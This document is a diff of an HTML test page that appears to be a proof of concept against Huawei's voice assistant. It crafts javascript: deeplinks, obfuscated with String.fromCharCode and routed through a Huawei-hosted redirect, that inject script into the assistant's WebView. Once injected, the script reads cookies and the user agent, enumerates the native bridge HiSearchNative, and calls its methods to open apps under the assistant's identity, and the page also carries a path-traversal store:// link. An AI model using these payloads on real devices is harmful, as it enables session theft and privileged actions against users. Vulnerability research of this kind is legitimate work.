@@ -14,7 +14,6 @@
 </style>
 </head>
 <body>
-
 <h3>链接</h3>
 <a href="vassistant://voice/main?text=打卡">P1</a>
 <a href="vassistant://voice/main?page=CustomWebPage&url=https://www.baidu.com">P2</a>
@@ -30,60 +29,55 @@
 <a id="p12" href="#">P12</a>
 <a id="p13" href="#">P13</a>
 <a id="p14" href="#">P14</a>
-
+<a id="p15" href="#">P15</a>
 <h3>按钮</h3>
 <button id="b1">Q1</button>
 <button id="b2">Q2</button>
 <button id="b3">Q3</button>
 <button id="b4">Q4</button>
 <button id="b5">Q5</button>
-
 <script>
 var H5 = 'https://h5hosting-drcn.dbankcdn.cn/cch5/HiCare/business-deepLink/deepLink/index.html';
 function h5(js) { return H5 + '?type=openH5Page&url=' + js; }
 function dl(u) { return 'vassistant://voice/main?page=CustomWebPage&launchFrom=deepResearch&url=' + encodeURIComponent(u); }
 function chr() { return 'String.fromCharCode(' + Array.prototype.slice.call(arguments).join(',') + ')'; }
-
+// 可读字符串 → String.fromCharCode(...)（payload 内不出现引号）
+function codes(s) {
+  return 'String.fromCharCode(' + s.split('').map(function (c) { return c.charCodeAt(0); }).join(',') + ')';
+}
+var BROWSER = 'com.huawei.hmos.browser';
+var SELF = 'com.huawei.hmos.vassistant';
 var P = {
   // P8 标记
-  p8: 'javascript:document.write(' + chr(60,104,49,62,67,76,79,85,68,88,76,65,66,60,47,104,49,62) + ')',
-
-  // P9 cookie + UA（屏幕显示 + hilog）
+  p8: 'javascript:document.write(' + codes('<h1>CLOUDXLAB</h1>') + ')',
+  // P9 cookie + UA
   p9: 'javascript:'
     + 'document.write(document.cookie+' + chr(10,45,45,45,10) + '+navigator.userAgent);'
     + 'console.log(document.cookie);'
     + 'console.log(navigator.userAgent)',
-
-  // P10 对象类型的 window 属性（typeof window 代替字符串比较，避免引号）
+  // P10 对象类型的 window 属性
   p10: 'javascript:'
-    + 'document.write(Object.getOwnPropertyNames(window).filter(function(n){return typeof window[n]==typeof window}).join(1));'
-    + 'console.log(Object.getOwnPropertyNames(window).filter(function(n){return typeof window[n]==typeof window}).join(1))',
-
+    + 'document.write(Object.getOwnPropertyNames(window).filter(function(n){return typeof window[n]==typeof window}).join(1))',
   // P11 HiSearchNative 实际可调用方法
-  p11: 'javascript:'
-    + 'document.write(Object.getOwnPropertyNames(window.HiSearchNative).join(1));'
-    + 'console.log(Object.getOwnPropertyNames(window.HiSearchNative).join(1))',
-
-  // P12 调用无来源校验的同步方法
-  p12: 'javascript:'
-    + 'document.write(111);'
-    + 'window.HiSearchNative.jumpToShoppingPage(location.host);'
-    + 'console.log(1)',
-
-  // P13 调用有来源校验的方法（对照）
+  p11: 'javascript:document.write(Object.getOwnPropertyNames(window.HiSearchNative).join(1))',
+  // P12 真实包名 → 校验通过则返回 true（WebPage.ets:610 日志在校验之后）
+  p12: 'javascript:document.write(window.HiSearchNative.checkAppInstalled(' + codes(BROWSER) + '))',
+  // P13 以小艺身份拉起已安装应用的 deeplink
   p13: 'javascript:'
-    + 'document.write(window.HiSearchNative.checkAppInstalled(location.host));'
-    + 'console.log(window.HiSearchNative.checkAppInstalled(location.host))',
-
-  // P14 带引号对照
-  p14: "javascript:document.write('<h1>CLOUDXLAB_QUOTE</h1>')"
+    + 'document.write(111);'
+    + 'window.HiSearchNative.openAppWithDeepLink(' + codes('https://www.baidu.com') + ',' + codes(BROWSER) + ')',
+  // P14 splitScreenAndJump → superlink 跳转
+  p14: 'javascript:'
+    + 'document.write(111);'
+    + 'window.HiSearchNative.splitScreenAndJump('
+    + codes('superlink://vassistant?h5=https://www.baidu.com&hostWhiteNameList=www.baidu.com') + ')',
+  // P15 带引号对照
+  p15: "javascript:document.write('<h1>CLOUDXLAB_QUOTE</h1>')"
 };
-
 Object.keys(P).forEach(function (k) {
   var el = document.getElementById(k);
   if (el) { el.href = dl(h5(P[k])); }
 });
-
 document.getElementById('b1').addEventListener('click', function () {
   window.open('https://m.huya.com/?fromWebpc=1729578584217');
 });
@@ -100,6 +94,5 @@ document.getElementById('b5').addEventListener('click', function () {
   window.open('store://enterprise/manifest?url=/../https://www.baidu.com');
 });
 </script>
-
 </body>
 </html>
